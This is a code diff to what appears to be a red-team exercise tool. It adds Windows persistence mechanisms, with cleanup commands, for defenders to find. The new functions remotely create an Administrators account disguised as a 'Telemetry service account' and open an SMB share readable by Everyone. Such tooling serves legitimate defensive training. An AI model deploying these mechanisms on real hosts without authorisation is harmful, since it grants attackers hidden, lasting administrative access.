@@ -121,6 +121,56 @@ def scheduled_task(ctx, ip, fh, names):
                   f"Move-Item -Path '{script}' -Destination '{script}.tlaloc-bak' -Force"])
 
 
+def local_user(ctx, ip, fh, names):
+    """A real local admin account: blue must find and remove the user, not just a task."""
+    user = names.get("user") or f"svc-{names['stem']}"
+    rng = ctx.rng
+    alphabet = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789!@#$%^&*"
+    pw = (rng.choice("ABCDEFGHIJKLMNOPQRSTUVWXYZ")
+          + rng.choice("abcdefghijklmnopqrstuvwxyz") + rng.choice("0123456789")
+          + rng.choice("!@#$%^&*")
+          + "".join(rng.choice(alphabet) for _ in range(12)))
+    ps = (f"$pw = ConvertTo-SecureString '{pw}' -AsPlainText -Force; "
+          f"if (-not (Get-LocalUser -Name '{user}' -ErrorAction SilentlyContinue)) {{ "
+          f"New-LocalUser -Name '{user}' -Password $pw -PasswordNeverExpires "
+          "-Description 'Telemetry service account' -ErrorAction Stop | Out-Null }; "
+          f"Add-LocalGroupMember -Group 'Administrators' -Member '{user}' "
+          "-ErrorAction SilentlyContinue; "
+          f"if (Get-LocalUser -Name '{user}' -ErrorAction SilentlyContinue) "
+          "{ exit 0 } else { exit 1 }")
+    rc, out, err = _send(ctx, ip, fh, ps)
+    if rc != 0:
+        return Result(False, f"local_user on {ip}: {_why(rc, out, err)}")
+    detail = f"local admin user {user} (service account) id={user}"
+    check = (f"if (Get-LocalUser -Name '{user}' -ErrorAction SilentlyContinue) "
+             "{ exit 0 } else { exit 1 }")
+    return _done(ctx, ip, "persist-local-user", user, detail, check, [],
+                 [f"Remove-LocalUser -Name '{user}' -ErrorAction SilentlyContinue"],
+                 note=(f"local admin user {user} created; its password is not stored in "
+                       "the report — remove or reset the account"))
+
+
+def smb_share(ctx, ip, fh, names):
+    """An SMB share with a real path: another net-new artifact class blue has to find."""
+    share = names.get("share") or names.get("service") or names["stem"]
+    root = f"{names.get('payload_dir') or 'C:\\ProgramData'}\\{names['stem']}-share"
+    ps = (f"New-Item -ItemType Directory -Force -Path '{root}' | Out-Null; "
+          f"if (-not (Get-SmbShare -Name '{share}' -ErrorAction SilentlyContinue)) {{ "
+          f"New-SmbShare -Name '{share}' -Path '{root}' -ReadAccess 'Everyone' "
+          "-ErrorAction Stop | Out-Null }; "
+          f"if (Get-SmbShare -Name '{share}' -ErrorAction SilentlyContinue) "
+          "{ exit 0 } else { exit 1 }")
+    rc, out, err = _send(ctx, ip, fh, ps)
+    if rc != 0:
+        return Result(False, f"smb_share on {ip}: {_why(rc, out, err)}")
+    detail = f"SMB share {share} -> {root} (Everyone read) id={share}"
+    check = (f"if (Get-SmbShare -Name '{share}' -ErrorAction SilentlyContinue) "
+             "{ exit 0 } else { exit 1 }")
+    return _done(ctx, ip, "persist-smb-share", share, detail, check, [root],
+                 [f"Remove-SmbShare -Name '{share}' -Force",
+                  f"Move-Item -Path '{root}' -Destination '{root}.tlaloc-bak' -Force"])
+
+
 def defrun(ctx, ip, fh, names):
     """The default hive ships NO Run key and New-ItemProperty refuses a missing parent — hence the New-Item."""
     value = names["run_value"]
@@ -217,7 +267,8 @@ def wmisub(ctx, ip, fh, names):
 
 def watchpair(ctx, ip, fh, names):
     t1, t2 = names["task"], names["log_task"]
-    root = f"C:\\ProgramData\\Microsoft\\{names['service']}"
+    root = (f"{names.get('payload_dir') or 'C:\\ProgramData\\Microsoft'}"
+            f"\\{names['service']}")
     helper = f"{root}\\{names['stem']}-watch.ps1"
     p1, p2 = f"{root}\\{t1}.exe", f"{root}\\{t2}.exe"
 
@@ -397,6 +448,8 @@ def decoy(ctx, ip, fh, names):
 # persist.py's auto_order(windows=True) walks this order; the map owns mechanics, persist.py the choice.
 FAMILIES = {
     "scheduled_task": scheduled_task,
+    "local_user": local_user,
+    "smb_share": smb_share,
     "defrun": defrun,
     "runkey": runkey,
     "service": service,
